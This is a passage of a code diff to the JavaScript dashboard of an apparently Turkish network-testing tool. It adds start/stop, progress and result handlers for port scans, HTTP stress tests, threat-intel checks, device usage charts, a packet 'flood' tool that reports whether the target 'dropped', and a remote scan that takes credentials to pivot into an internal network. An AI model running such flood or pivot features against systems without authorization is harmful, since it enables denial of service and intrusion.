+  const color = before === false ? 'var(--w)' : (after === false ? 'var(--r)' : 'var(--g)');
+  setText('flood-target-state', statusText);
+  const ts=$('flood-target-state'); if(ts) ts.style.color=color;
+
+  if(data.latency_after_ms != null && Number.isFinite(Number(data.latency_after_ms))) {
+    setText('flood-latency', `${Number(data.latency_after_ms).toFixed(1)} ms`);
+  } else if(data.latency_ms != null && Number.isFinite(Number(data.latency_ms))) {
+    setText('flood-latency', `${Number(data.latency_ms).toFixed(1)} ms`);
+  }
+  if(data.packet_loss_after_pct != null) setText('flood-loss', `${Number(data.packet_loss_after_pct).toFixed(0)}%`);
+  else if(data.packet_loss_pct != null) setText('flood-loss', `${Number(data.packet_loss_pct).toFixed(0)}%`);
+
+  const summary = data.target_dropped ? 'Target dropped!' :
+                  (statusText === 'UNREACHABLE' ? 'Target unreachable before test' : 'Flood completed');
+  const cls = data.target_dropped ? 'err' : 'ok';
+  setHTML('flood-log',
+    `<div style="font-size:10px;color:var(--td);margin-bottom:8px">${esc(summary)}</div>` +
+    `<pre style="margin:0;white-space:pre-wrap;word-break:break-word">${esc(JSON.stringify(data,null,2))}</pre>`);
+  clog('flood',`Flood tamamlandı: ${data.packets_sent} paket · ${statusText}`,'info');
+}
+
+function handleFloodCancelled(data) {
+  if(floodTimer) { clearInterval(floodTimer); floodTimer=null; }
+  floodJobId=null;
+  btn('flood-btn',false);
+  stopBtn('flood-stop',true);
+  setText('flood-sent', data.packets_sent||0);
+  setText('flood-rate', data.req_per_sec||0);
+  setText('flood-timer', data.duration_actual != null ? `Stopped · ${Number(data.duration_actual).toFixed(1)}s` : 'Stopped');
+  setText('flood-target-state','STOPPED');
+  const ts=$('flood-target-state'); if(ts) ts.style.color='var(--w)';
+  setHTML('flood-log',`<pre style="margin:0;white-space:pre-wrap;word-break:break-word">⏹ Flood durduruldu\n${esc(JSON.stringify(data||{},null,2))}</pre>`);
+  clog('flood',`⏹ Flood durduruldu (${data?.packets_sent||0} paket)`,'warn');
 }
 
 // ── REMOTE SCAN ───────────────────────────────────────────────────────────────
 window.startRemoteScan = async function() {
   const target = $('remote-ip')?.value?.trim();
   if(!target) { alert('Please enter remote IP'); return; }
+  if(currentRemoteTask) { clog('remote','Remote tarama zaten çalışıyor','warn'); return; }
 
   btn('remote-btn',true);
+  stopBtn('remote-stop-btn',false);
   setProgress('stage-connect',0); setProgress('stage-port',0);
   setProgress('stage-service',0); setProgress('stage-internal',0);
   setHTML('remote-results','<span class="sp"></span> Scanning...');
 
-  const opts={traceroute:true,port_scan:true};
+  const opts={traceroute:true,port_scan:true,type:$('remote-type')?.value||'basic'};
+  const username=$('remote-user')?.value?.trim()||'';
+  const password=$('remote-pass')?.value||'';
+  if(username) { opts.username=username; opts.password=password; }
   const data=await api('/api/remote',{method:'POST',body:{target,options:opts}});
   if(data?.task_id) {
+    currentRemoteTask=data.task_id;
     activeTasks[data.task_id]={tool:'remote',target};
-    clog('remote',`Remote scan: ${target}`,'info');
-    // Stage progress sim
-    setTimeout(()=>setProgress('stage-connect',100),1500);
-    setTimeout(()=>setProgress('stage-port',60),2500);
-    setTimeout(()=>setProgress('stage-port',100),5000);
-    setTimeout(()=>setProgress('stage-service',80),6000);
-    setTimeout(()=>setProgress('stage-service',100),8000);
+    clog('remote',`Remote scan: ${target}${username?' · pivot user '+username:''}`,'info');
     const iv=setInterval(async()=>{
       const tasks=await api('/api/tasks');
-      if(!tasks?.active?.find(t=>t.id===data.task_id)){
-        clearInterval(iv); btn('remote-btn',false);
-        setProgress('stage-internal',100);
+      const entry=tasks?.active?.find(t=>t.id===currentRemoteTask);
+      if(!entry || entry.status==='cancelled') {
+        clearInterval(iv);
+        if(entry?.status==='cancelled') handleRemoteCancelled({task_id:currentRemoteTask,target});
+        else {
+          // Görev kayboldu; ilerlemeyi tahmin etme. Son gelen remote_stage
+          // olayının değeri korunur.
+          currentRemoteTask=null; btn('remote-btn',false); stopBtn('remote-stop-btn',true);
+          clog('remote','Remote görevi sonlandı; son alınan aşama durumu korunuyor','warn');
+        }
       }
-    },2000);
-  } else { btn('remote-btn',false); }
+    },1000);
+  } else { btn('remote-btn',false); stopBtn('remote-stop-btn',true); }
 };
 
+window.stopRemoteScan = async function() {
+  if(!currentRemoteTask) { clog('remote','Aktif remote tarama yok','warn'); return; }
+  const res=await cancelTask(currentRemoteTask);
+  if(res?.status==='stopped') {
+    setHTML('remote-results','<span style="color:var(--w)">⏹ Durduruluyor...</span>');
+    clog('remote','⏹ Remote tarama durduruluyor','warn');
+  }
+};
+
+function applyRemoteStages(stages) {
+  const map={connect:'stage-connect',port:'stage-port',service:'stage-service',internal:'stage-internal'};
+  (stages||[]).forEach(s=>{
+    const id=map[s.step]; if(!id) return;
+    const p=s.progress != null ? Number(s.progress)
+      : (s.status==='completed'||s.status==='success'||s.status==='skipped') ? 100 : 0;
+    setProgress(id,p);
+  });
+}
+
+function handleRemoteStage(data) {
+  if(!currentRemoteTask || (data.task_id && data.task_id!==currentRemoteTask)) return;
+  const map={connect:'stage-connect',port:'stage-port',service:'stage-service',internal:'stage-internal'};
+  const id=map[data.stage];
+  if(id && data.progress != null) setProgress(id,Number(data.progress));
+  if(['failed','error','auth_failed'].includes(data.status)) {
+    clog('remote',`${data.stage}: ${data.status}`,'err');
+  }
+}
+
 function handleRemoteComplete(data) {
+  currentRemoteTask=null;
   btn('remote-btn',false);
-  setProgress('stage-connect',100); setProgress('stage-port',100);
-  setProgress('stage-service',100); setProgress('stage-internal',100);
-  setHTML('remote-results',`<pre>${JSON.stringify(data,null,2)}</pre>`);
-  clog('remote',`Remote scan tamamlandı: ${data.target}`,'ok');
+  stopBtn('remote-stop-btn',true);
+  applyRemoteStages(data.stages);
+  setHTML('remote-results',`<pre style="white-space:pre-wrap;word-break:break-word">${esc(JSON.stringify(data,null,2))}</pre>`);
+  const pivot=data.internal_network;
+  const note=pivot?.status||'pivot yok';
+  clog('remote',`Remote scan tamamlandı: ${data.target} · ${data.status} · pivot: ${note}`,data.status==='error'?'err':'ok');
+}
+
+function handleRemoteCancelled(data) {
+  currentRemoteTask=null;
+  btn('remote-btn',false);
+  stopBtn('remote-stop-btn',true);
+  applyRemoteStages(data.stages||[]);
+  setHTML('remote-results',`<div style="color:var(--w)">⏹ Remote tarama durduruldu${data?.target?' — '+esc(data.target):''}</div>`);
+  clog('remote',`⏹ Remote tarama durduruldu${data?.target?' — '+data.target:''}`,'warn');
 }
 
 // ── PING ─────────────────────────────────────────────────────────────────────
@@ -1026,6 +1999,27 @@ window.updatePortPreset = function() {
   if(v&&PORT_PRESETS[v]) setVal('port-list',PORT_PRESETS[v]);
 };
 
+let currentPortScan = null;
+
+function renderPortResults(data) {
+  if(!data) return;
+  const open = data.open_ports||[];
+  const all  = data.ports||[];
+  setText('port-open',    open.length);
+  setText('port-closed',  all.filter(p=>p.status==='closed').length);
+  setText('port-filtered',all.filter(p=>p.status==='filtered').length);
+
+  const chips=$('port-chips');
+  if(chips) chips.innerHTML=open.map(p=>`<span class="chip open">${p.port}/${p.service}</span>`).join('');
+
+  const cancelled = data.status === 'cancelled';
+  clog('port', cancelled
+    ? `Port scan durduruldu — ${open.length} açık port (${data.duration||0}s)`
+    : `${data.target||''}: ${open.length} open ports in ${data.duration||'?'}s`,
+    cancelled ? 'warn' : (open.length ? 'ok' : 'info'));
+  if(!cancelled) open.forEach(p=>clog('port',`${p.port}/tcp OPEN ${p.service||''}`,'ok'));
+}
+
 window.doPortScan = async function() {
   const sel    = $('port-sel')?.value;
   const input  = $('port-target')?.value?.trim();
@@ -1034,25 +2028,50 @@ window.doPortScan = async function() {
 
   const ports=$('port-list')?.value||'22,80,443';
   btn('port-btn',true);
+  const stopBtn=$('port-stop-btn'); if(stopBtn) stopBtn.disabled=false;
   setHTML('port-chips','');
   setText('port-open','0'); setText('port-closed','0'); setText('port-filtered','0');
 
-  const data=await api('/api/test/portscan',{method:'POST',body:{target,ports}});
-  btn('port-btn',false);
-  if(!data) return;
+  try {
+    const started = await api('/api/test/portscan',{method:'POST',body:{target,ports}});
+    if(!started?.scan_id) throw new Error('Tarama başlatılamadı');
+    currentPortScan = started.scan_id;
+    clog('port',`Port scan başlatıldı (${started.total||'?'} port)`,'info');
 
-  const open=data.open_ports||[];
-  const all=data.ports||[];
-  setText('port-open',   open.length);
-  setText('port-closed', all.filter(p=>p.status==='closed').length);
-  setText('port-filtered',all.filter(p=>p.status==='filtered').length);
+    const timer = setInterval(async () => {
+      if(!currentPortScan) { clearInterval(timer); return; }
+      try {
+        const data = await api(`/api/test/portscan/status/${currentPortScan}`);
+        if(!data) return;
+        if(data.status === 'completed' || data.status === 'cancelled') {
+          clearInterval(timer);
+          renderPortResults(data);
+          btn('port-btn',false);
+          const sb=$('port-stop-btn'); if(sb) sb.disabled=true;
+          currentPortScan=null;
+        } else {
+          setText('port-open',(data.open_ports||[]).length);
+        }
+      } catch(e) {
+        clearInterval(timer);
+        clog('port',`Status hatası: ${e.message}`,'err');
+      }
+    }, 500);
+  } catch(e) {
+    btn('port-btn',false);
+    const sb=$('port-stop-btn'); if(sb) sb.disabled=true;
+    clog('port',`Port scan hatası: ${e.message}`,'err');
+  }
+};
 
-  const chips=$('port-chips');
-  if(chips) chips.innerHTML=open.map(p=>`<span class="chip open">${p.port}/${p.service}</span>`).join('');
-
-  // Console
-  clog('port',`${target}: ${open.length} open ports in ${data.duration||'?'}s`,open.length?'ok':'info');
-  open.forEach(p=>clog('port',`${p.port}/tcp OPEN ${p.service||''}`,'ok'));
+window.stopPortScan = async function() {
+  if(!currentPortScan) { clog('port','Aktif port taraması yok','warn'); return; }
+  try {
+    await api(`/api/test/portscan/cancel/${currentPortScan}`,{method:'POST'});
+    clog('port','Port scan durduruldu','warn');
+  } catch(e) {
+    clog('port',`Durdurma hatası: ${e.message}`,'err');
+  }
 };
 
 // ── HTTP TEST ─────────────────────────────────────────────────────────────────
@@ -1161,6 +2180,28 @@ window.doDNSLookup = async function() {
 };
 
 // ── STRESS TEST ───────────────────────────────────────────────────────────────
+let currentStressTask = null;
+
+function renderStressResults(data, cancelled) {
+  if(!data) return;
+  setText('stress-rps',   data.req_per_sec||data.rps||0);
+  setText('stress-avg',   data.avg_ms||data.avg_latency_ms||0);
+  setText('stress-total', data.total_requests||data.sent||0);
+  setText('stress-errors',data.errors||0);
+
+  const c=$('stress-console');
+  if(c){
+    const empty=c.querySelector('.con-empty'); if(empty) empty.remove();
+    const pre=document.createElement('pre');
+    pre.style.cssText='color:var(--t);font-size:11px;white-space:pre-wrap';
+    pre.textContent=(cancelled?'⏹ Test durduruldu\n':'')+
+      `Target   : ${data.target||''}\nDuration : ${data.duration||'?'}s\nThreads  : ${data.threads||'?'}\n`+
+      `Reqs     : ${data.total_requests||0}\nErrors   : ${data.errors||0}\n`+
+      `Avg      : ${data.avg_ms||data.avg_latency_ms||0}ms\nReq/sec  : ${data.req_per_sec||data.rps||0}`;
+    c.appendChild(pre); c.scrollTop=c.scrollHeight;
+  }
+}
+
 window.doStressTest = async function() {
   const url=$('stress-url')?.value?.trim();
   if(!url) { alert('Please enter a URL'); return; }
@@ -1168,25 +2209,53 @@ window.doStressTest = async function() {
   const threads=parseInt($('stress-threads')?.value||5);
 
   btn('stress-btn',true);
+  const stopBtn=$('stress-stop-btn'); if(stopBtn) stopBtn.disabled=false;
 
-  const data=await api('/api/test/stress',{method:'POST',body:{target:url,duration,threads}});
-  btn('stress-btn',false);
-  if(!data) return;
+  try {
+    const started=await api('/api/test/stress',{method:'POST',body:{target:url,duration,threads}});
+    if(!started?.task_id) throw new Error(started?.error||'Test başlatılamadı');
+    currentStressTask=started.task_id;
+    clog('stress',`Stress test başlatıldı: ${url} (${duration}s, ${threads} thread)`,'info');
 
-  setText('stress-rps',data.req_per_sec||0);
-  setText('stress-avg',data.avg_ms||0);
-  setText('stress-total',data.total_requests||0);
-  setText('stress-errors',data.errors||0);
-
-  const c=$('stress-console');
-  if(c){
-    const empty=c.querySelector('.con-empty');if(empty)empty.remove();
-    const pre=document.createElement('pre');
-    pre.style.cssText='color:var(--t);font-size:11px;white-space:pre-wrap';
-    pre.textContent=`Target   : ${data.target}\nDuration : ${data.duration}s\nThreads  : ${data.threads}\nReqs     : ${data.total_requests}\nErrors   : ${data.errors}\nAvg      : ${data.avg_ms}ms\nReq/sec  : ${data.req_per_sec}`;
-    c.appendChild(pre); c.scrollTop=c.scrollHeight;
+    const timer=setInterval(async()=>{
+      if(!currentStressTask) { clearInterval(timer); return; }
+      try {
+        const data=await api(`/api/test/stress/status/${currentStressTask}`);
+        if(!data) return;
+        if(data.status==='completed'||data.status==='cancelled') {
+          clearInterval(timer);
+          renderStressResults(data, data.status==='cancelled');
+          btn('stress-btn',false);
+          const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+          currentStressTask=null;
+        } else {
+          setText('stress-total', data.requests||0);
+          setText('stress-errors',data.errors||0);
+        }
+      } catch(e) {
+        clearInterval(timer);
+        btn('stress-btn',false);
+        const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+        currentStressTask=null;
+        clog('stress',`Status hatası: ${e.message}`,'err');
+      }
+    }, 500);
+  } catch(e) {
+    btn('stress-btn',false);
+    const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+    clog('stress',`Stress hatası: ${e.message}`,'err');
   }
-  clog('stress',`${url}: ${data.req_per_sec} req/s, avg ${data.avg_ms}ms`,'info');
+};
+
+window.stopStressTest = async function() {
+  if(!currentStressTask) { clog('stress','Aktif stress test yok','warn'); return; }
+  try {
+    await api(`/api/test/stress/cancel/${currentStressTask}`,{method:'POST'});
+    const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+    clog('stress','⏹ Stress test durduruluyor...','warn');
+  } catch(e) {
+    clog('stress',`Durdurma hatası: ${e.message}`,'err');
+  }
 };
 
 function handleStressProgress(data) {
@@ -1196,10 +2265,21 @@ function handleStressProgress(data) {
 }
 function handleStressComplete(data) {
   setText('stress-rps',data.req_per_sec||0);
-  setText('stress-avg',data.avg_latency_ms||0);
+  setText('stress-avg',data.avg_latency_ms||data.avg_ms||0);
   setText('stress-total',data.total_requests||0);
   setText('stress-errors',data.errors||0);
-  clog('stress',`Tamamlandı: ${data.network_status} | ${data.req_per_sec} req/s`,'info');
+  btn('stress-btn',false);
+  const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+  currentStressTask=null;
+  clog('stress',`Tamamlandı: ${data.network_status||''} | ${data.req_per_sec||0} req/s`,'info');
+}
+function handleStressCancelled(data) {
+  btn('stress-btn',false);
+  const sb=$('stress-stop-btn'); if(sb) sb.disabled=true;
+  currentStressTask=null;
+  setText('stress-total', data.results?.total_requests||0);
+  setText('stress-errors', data.results?.errors||0);
+  clog('stress','⏹ Stress test durduruldu','warn');
 }
 
 // ── SECURITY ──────────────────────────────────────────────────────────────────
@@ -1208,21 +2288,36 @@ window.doSecurityCheck = async function() {
   const input  = $('sec-target')?.value?.trim();
   const target = input||sel;
   if(!target) { alert('Please select or enter a target'); return; }
+  if(currentSecurityTask) { clog('security','Güvenlik kontrolü zaten çalışıyor','warn'); return; }
 
   btn('sec-btn',true);
+  stopBtn('sec-stop-btn',false);
   const data=await api('/api/security',{method:'POST',body:{target}});
   if(data?.task_id) {
+    currentSecurityTask=data.task_id;
     clog('security',`Security check: ${target}`,'info');
     const iv=setInterval(async()=>{
       const tasks=await api('/api/tasks');
-      if(!tasks?.active?.find(t=>t.id===data.task_id)){
-        clearInterval(iv); btn('sec-btn',false);
+      const entry=tasks?.active?.find(t=>t.id===currentSecurityTask);
+      if(!entry || entry.status==='cancelled') {
+        clearInterval(iv);
+        if(entry?.status==='cancelled') handleSecurityCancelled({task_id:currentSecurityTask,target});
+        else { currentSecurityTask=null; btn('sec-btn',false); stopBtn('sec-stop-btn',true); }
       }
-    },2000);
-  } else { btn('sec-btn',false); }
+    },1000);
+  } else { btn('sec-btn',false); stopBtn('sec-stop-btn',true); }
+};
+
+window.stopSecurityCheck = async function() {
+  if(!currentSecurityTask) { clog('security','Aktif güvenlik kontrolü yok','warn'); return; }
+  const res=await cancelTask(currentSecurityTask);
+  if(res?.status==='stopped') clog('security','⏹ Güvenlik kontrolü durduruluyor','warn');
 };
 
 function handleSecurityResult(data) {
+  currentSecurityTask=null;
+  btn('sec-btn',false);
+  stopBtn('sec-stop-btn',true);
   setText('sec-threat-score', data.score||0);
   $('sec-threat-score').style.color=data.score>70?'var(--g)':data.score>40?'var(--w)':'var(--r)';
   clog('security',`${data.target}: Score ${data.score}/100 (${data.grade})`,'ok');
@@ -1236,14 +2331,80 @@ function handleSecurityResult(data) {
   }
 }
 
+function handleSecurityCancelled(data) {
+  currentSecurityTask=null;
+  btn('sec-btn',false);
+  stopBtn('sec-stop-btn',true);
+  clog('security',`⏹ Güvenlik kontrolü durduruldu${data?.target?' — '+data.target:''}`,'warn');
+  const c=$('sec-console');
+  if(c) {
+    const pre=document.createElement('pre');
+    pre.style.cssText='color:var(--w);font-size:11px;white-space:pre-wrap';
+    pre.textContent=`⏹ Durduruldu${data?.target?' — '+data.target:''}`;
+    const empty=c.querySelector('.con-empty'); if(empty) empty.remove();
+    c.appendChild(pre); c.scrollTop=c.scrollHeight;
+  }
+}
+
 window.checkThreatIntel = async function() {
   const sel    = $('sec-sel')?.value;
   const input  = $('sec-target')?.value?.trim();
   const target = input||sel;
   if(!target) { alert('Please enter an IP'); return; }
+  if(currentThreatTask) { clog('threat_intel','Threat intel zaten çalışıyor','warn'); return; }
+
+  btn('threat-btn',true);
+  stopBtn('threat-stop-btn',false);
   const data=await api('/api/threat',{method:'POST',body:{target}});
-  if(data?.task_id) clog('threat_intel',`Threat intel: ${target}`,'info');
+  if(data?.task_id) {
+    currentThreatTask=data.task_id;
+    clog('threat_intel',`Threat intel: ${target}`,'info');
+    const iv=setInterval(async()=>{
+      const tasks=await api('/api/tasks');
+      const entry=tasks?.active?.find(t=>t.id===currentThreatTask);
+      if(!entry || entry.status==='cancelled') {
+        clearInterval(iv);
+        if(entry?.status==='cancelled') handleThreatCancelled({task_id:currentThreatTask,target});
+        else { currentThreatTask=null; btn('threat-btn',false); stopBtn('threat-stop-btn',true); }
+      }
+    },500);
+  } else { btn('threat-btn',false); stopBtn('threat-stop-btn',true); }
 };
+
+window.stopThreatIntel = async function() {
+  if(!currentThreatTask) { clog('threat_intel','Aktif threat intel yok','warn'); return; }
+  const res=await cancelTask(currentThreatTask);
+  if(res?.status==='stopped') clog('threat_intel','⏹ Threat intel durduruluyor','warn');
+};
+
+function handleThreatResult(data) {
+  currentThreatTask=null;
+  btn('threat-btn',false);
+  stopBtn('threat-stop-btn',true);
+  const score=Number(data.confidence||0);
+  const scoreEl=$('sec-threat-score');
+  if(scoreEl) {
+    scoreEl.textContent=score;
+    scoreEl.style.color=data.malicious?'var(--r)':(score>0?'var(--w)':'var(--g)');
+  }
+  const level=data.malicious?'err':(data.verdict==='ERROR'?'err':'info');
+  clog('threat_intel',`${data.ip||data.target||''}: ${data.verdict||'checked'} · ${score}% · ${data.sources?.length||0} kaynak`,level);
+  const c=$('sec-console');
+  if(c) {
+    const pre=document.createElement('pre');
+    pre.style.cssText='color:var(--t);font-size:11px;white-space:pre-wrap';
+    pre.textContent=JSON.stringify(data,null,2);
+    const empty=c.querySelector('.con-empty'); if(empty) empty.remove();
+    c.appendChild(pre); c.scrollTop=c.scrollHeight;
+  }
+}
+
+function handleThreatCancelled(data) {
+  currentThreatTask=null;
+  btn('threat-btn',false);
+  stopBtn('threat-stop-btn',true);
+  clog('threat_intel',`⏹ Threat intel durduruldu${data?.target?' — '+data.target:''}`,'warn');
+}
 
 // ── LOGS ─────────────────────────────────────────────────────────────────────
 window.loadLogs = async function() {
@@ -1272,39 +2433,117 @@ window.exportLogs = async function() {
 };
 
 // ── DEVICE DETAIL ─────────────────────────────────────────────────────────────
-window.loadDeviceDetails = async function(ip) {
+function deviceInfoHTML(ip, data) {
+  const d = data?.device || {};
+  const ports = Array.isArray(data?.open_ports) ? data.open_ports : [];
+  const rows = [
+    ['IP Adresi', ip],
+    ['Kime ait', d.owner || d.hostname || d.vendor || 'Bilinmiyor'],
+    ['Cihaz adı (Hostname)', d.hostname || '--'],
+    ['MAC Adresi', d.mac || '--'],
+    ['Üretici (Vendor)', d.vendor || '--'],
+    ['Cihaz tipi', d.device_type || d.type || '--'],
+    ['Durum', d.status || '--'],
+    ['Ağ geçidi mi?', d.is_gateway ? 'Evet' : 'Hayır'],
+    ['Bu makine mi?', d.is_self ? 'Evet' : 'Hayır'],
+    ['Açık portlar', ports.length ? ports.join(', ') : 'Yok / taranmadı']
+  ];
+  return '<div style="font-family:var(--mono);font-size:11px;line-height:1.9">' +
+    rows.map(([k,v]) => `<div><span style="color:var(--td)">${esc(k)}:</span> <span style="color:var(--c)">${esc(String(v))}</span></div>`).join('') +
+    '</div>';
+}
+
+async function showDeviceInfo(ip) {
   if(!ip) return;
-  const el=$('device-detail-content');
-  if(!el) return;
-  const dev=devices.find(d=>d.ip===ip);
-  el.textContent=JSON.stringify(dev||{},null,2);
-  const scan=await api('/api/test/portscan',{method:'POST',body:{target:ip,ports:'22,80,443,3389,8080,3306'}});
-  if(scan) el.textContent=JSON.stringify({device:dev,open_ports:scan.open_ports},null,2);
+  const targets = ['topology-device-info','device-detail-content'].map(id=>$(id)).filter(Boolean);
+  targets.forEach(el => { el.innerHTML = '<span class="dim">Sorgulanıyor...</span>'; });
+  try {
+    const data = await api(`/api/devices/${encodeURIComponent(ip)}/details`);
+    const html = deviceInfoHTML(ip, data);
+    targets.forEach(el => { el.innerHTML = html; });
+    const dev = data?.device;
+    if(dev) {
+      const idx = devices.findIndex(d => d.ip === ip);
+      if(idx >= 0) devices[idx] = Object.assign({}, devices[idx], dev);
+      else devices.push(dev);
+    }
+    clog('topology', `${ip} → ${dev?.owner || dev?.vendor || 'bilinmiyor'}`, 'ok');
+  } catch(e) {
+    targets.forEach(el => { el.textContent = `Bilgi alınamadı: ${e.message}`; });
+    clog('topology', `Device info error: ${e.message}`, 'err');
+  }
+}
+
+window.loadDeviceDetails = async function(ip) {
+  await showDeviceInfo(ip);
 };
 
 // ── DEVICE USAGE ──────────────────────────────────────────────────────────────
-function updateDeviceUsage() {
+async function updateDeviceUsage() {
   const list=$('device-usage-list');
-  if(!list||!devices.length) return;
-  list.innerHTML=devices.map(d=>`
+  let rows=[];
+  try {
+    const data = await api('/api/devices/usage');
+    rows = data?.devices || [];
+    setText('device-usage-total',
+      `TOPLAM ${fmt(data?.total_in_mb*1048576||0)} IN / ${fmt(data?.total_out_mb*1048576||0)} OUT · ${data?.total_packets||0} paket`);
+  } catch(e) {
+    setText('device-usage-total','Kullanım verisi alınamadı');
+  }
+
+  if(!rows.length && devices.length) {
+    rows = devices.map(d=>({
+      ip:d.ip, hostname:d.hostname||'', packets:0,
+      in_bytes:0, out_bytes:0, total_bytes:0,
+      in_mb:0, out_mb:0, total_mb:0, in_pct:0, out_pct:0
+    }));
+  }
+
+  deviceUsageHistory.push({
+    t: Date.now(),
+    rows: rows.slice(0,10).map(r=>({ ip:r.ip, packets:r.packets||0, total_mb:r.total_mb||0 }))
+  });
+  if(deviceUsageHistory.length>30) deviceUsageHistory.shift();
+
+  updateDeviceBandwidthChart(rows);
+  if(!list) return;
+  if(!rows.length) {
+    list.innerHTML='<div style="padding:32px;text-align:center;color:var(--td)">Henüz trafik verisi yok. Capture başlatın.</div>';
+    return;
+  }
+
+  list.innerHTML=rows.map(r=>`
     <div style="display:flex;align-items:center;gap:12px;padding:10px;border-bottom:1px solid var(--b)">
-      <div style="font-family:var(--mono);color:var(--c);width:130px">${esc(d.ip)}</div>
+      <div style="font-family:var(--mono);color:var(--c);width:130px">
+        ${esc(r.ip)}
+        <div style="font-size:9px;color:var(--td)">${esc(r.hostname||'')}</div>
+      </div>
       <div style="flex:1">
-        <div style="font-size:10px;color:var(--td);margin-bottom:3px">IN</div>
+        <div style="font-size:10px;color:var(--td);margin-bottom:3px">IN ${fmt(r.in_bytes||0)} · ${r.in_pct||0}%</div>
         <div style="background:var(--bg3);border-radius:3px;height:5px;overflow:hidden">
-          <div style="width:${Math.random()*80}%;height:5px;background:var(--g);border-radius:3px"></div>
+          <div style="width:${Math.min(100,Math.max(0,r.in_pct||0))}%;height:5px;background:var(--g);border-radius:3px"></div>
         </div>
       </div>
       <div style="flex:1">
-        <div style="font-size:10px;color:var(--td);margin-bottom:3px">OUT</div>
+        <div style="font-size:10px;color:var(--td);margin-bottom:3px">OUT ${fmt(r.out_bytes||0)} · ${r.out_pct||0}%</div>
         <div style="background:var(--bg3);border-radius:3px;height:5px;overflow:hidden">
-          <div style="width:${Math.random()*60}%;height:5px;background:var(--c);border-radius:3px"></div>
+          <div style="width:${Math.min(100,Math.max(0,r.out_pct||0))}%;height:5px;background:var(--c);border-radius:3px"></div>
         </div>
       </div>
-      <div style="font-family:var(--mono);font-size:10px;color:var(--td)">${d.hostname||'--'}</div>
+      <div style="font-family:var(--mono);font-size:10px;color:var(--td);white-space:nowrap">${r.packets||0} pk</div>
     </div>
   `).join('');
 }
+
+function updateDeviceBandwidthChart(rows) {
+  if(!charts.devBw) return;
+  const top=(rows||[]).slice(0,8);
+  charts.devBw.data.labels=top.map(r=>r.ip);
+  charts.devBw.data.datasets[0].data=top.map(r=>r.in_mb||0);
+  charts.devBw.data.datasets[1].data=top.map(r=>r.out_mb||0);
+  charts.devBw.update('none');
+}
+window.updateDeviceUsage = updateDeviceUsage;
 
 // ── CHARTS ───────────────────────────────────────────────────────────────────
 function initCharts() {
@@ -1352,11 +2591,14 @@ function initCharts() {
   if(dCtx) {
     charts.devBw=new Chart(dCtx,{
       type:'bar',
-      data:{labels:[],datasets:[{label:'Packets',data:[],backgroundColor:'rgba(0,212,255,.5)',borderColor:'#00d4ff',borderWidth:1}]},
+      data:{labels:[],datasets:[
+        {label:'IN MB',data:[],backgroundColor:'rgba(0,255,157,.5)',borderColor:'#00ff9d',borderWidth:1},
+        {label:'OUT MB',data:[],backgroundColor:'rgba(0,212,255,.5)',borderColor:'#00d4ff',borderWidth:1}
+      ]},
       options:{responsive:true,maintainAspectRatio:false,animation:{duration:300},
-        plugins:{legend:{display:false}},
-        scales:{y:{grid:{color:'rgba(26,38,64,.5)'},ticks:{color:'#4a6580',font:{size:9}}},
-                x:{ticks:{color:'#7a9ab8',font:{family:'JetBrains Mono',size:9},maxRotation:30}}}}
+        plugins:{legend:{labels:{color:'#7a9ab8',font:{family:'JetBrains Mono',size:9}}}},
+        scales:{y:{stacked:true,grid:{color:'rgba(26,38,64,.5)'},ticks:{color:'#4a6580',font:{size:9}}},
+                x:{stacked:true,ticks:{color:'#7a9ab8',font:{family:'JetBrains Mono',size:9},maxRotation:30}}}}
     });
   }
 }
@@ -1383,6 +2625,8 @@ function drawPingChart(times) {
 }
 
 // ── TOPOLOGY MAP ─────────────────────────────────────────────────────────────
+let topologyNodes = [];
+
 function drawTopologyMap() {
   const canvas=$('topology-canvas');
   if(!canvas) return;
@@ -1391,6 +2635,7 @@ function drawTopologyMap() {
   canvas.width=W;
   ctx.clearRect(0,0,W,H);
 
+  topologyNodes = [];
   const cx=W/2, cy=H/2-20;
   const gw=network?.gateway, myIp=network?.ip;
 
@@ -1402,6 +2647,7 @@ function drawTopologyMap() {
   ctx.fillText('GW',cx,cy+3);
   ctx.fillStyle='#ffb800'; ctx.font='9px JetBrains Mono';
   ctx.fillText(gw||'--',cx,cy+26);
+  topologyNodes.push({x:cx, y:cy, ip:gw, type:'gateway', radius:14});
 
   // My node
   const myX=cx-80, myY=cy+70;
@@ -1414,6 +2660,7 @@ function drawTopologyMap() {
   ctx.fillText('ME',myX,myY+3);
   ctx.fillStyle='#00ff9d'; ctx.font='9px JetBrains Mono';
   ctx.fillText(myIp||'--',myX,myY+20);
+  topologyNodes.push({x:myX, y:myY, ip:myIp, type:'self', radius:10});
 
   // Devices
   const devSlice=devices.slice(0,12);
@@ -1430,6 +2677,7 @@ function drawTopologyMap() {
     ctx.shadowBlur=0;
     ctx.fillStyle='#7a9ab8'; ctx.font='8px JetBrains Mono'; ctx.textAlign='center';
     ctx.fillText(d.ip,x,y+18);
+    topologyNodes.push({x:x, y:y, ip:d.ip, type:'device', radius:7, device:d});
   });
 }
 
@@ -1441,6 +2689,7 @@ function handleBandwidthResult(data) {
 // ── INIT ─────────────────────────────────────────────────────────────────────
 async function init() {
   initTabs();
+  initTerminalInput();
   initEventBox();
   initNavScroll();
   connectWS();
@@ -1448,16 +2697,24 @@ async function init() {
   // Chart.js yükle
   const script=document.createElement('script');
   script.src='https://cdnjs.cloudflare.com/ajax/libs/Chart.js/4.4.1/chart.umd.min.js';
-  script.onload=()=>initCharts();
+  script.onload=()=>{ initCharts(); updateDeviceUsage(); };
   document.head.appendChild(script);
 
   // Metrics her 5s
   setInterval(pollMetrics,5000);
   pollMetrics();
 
+  // Device usage her 5s (gerçek trafik verisi)
+  setInterval(updateDeviceUsage,5000);
+  updateDeviceUsage();
+
+  // Wireshark arayüz listesi (sistemde gerçekten var olanlar)
+  loadInterfaces();
+
   // İlk network yükle — hemen selector'ları doldur
   setTimeout(async()=>{
-    const net = await api('/api/network');
+    const res = await api('/api/network/current');
+    const net = res?.network || res;
     if(net?.ip) {
       updateNetworkDisplay(net);  // fillSelectors() burada çağrılıyor
       clog('system', `Network: ${net.ip} | Gateway: ${net.gateway}`, 'ok');
@@ -1468,6 +2725,30 @@ async function init() {
       updateDeviceList(devs);  // fillSelectors() burada da çağrılıyor
     }
   }, 500);
+
+  // Topology canvas click handler
+  const topoCanvas=$('topology-canvas');
+  if(topoCanvas) {
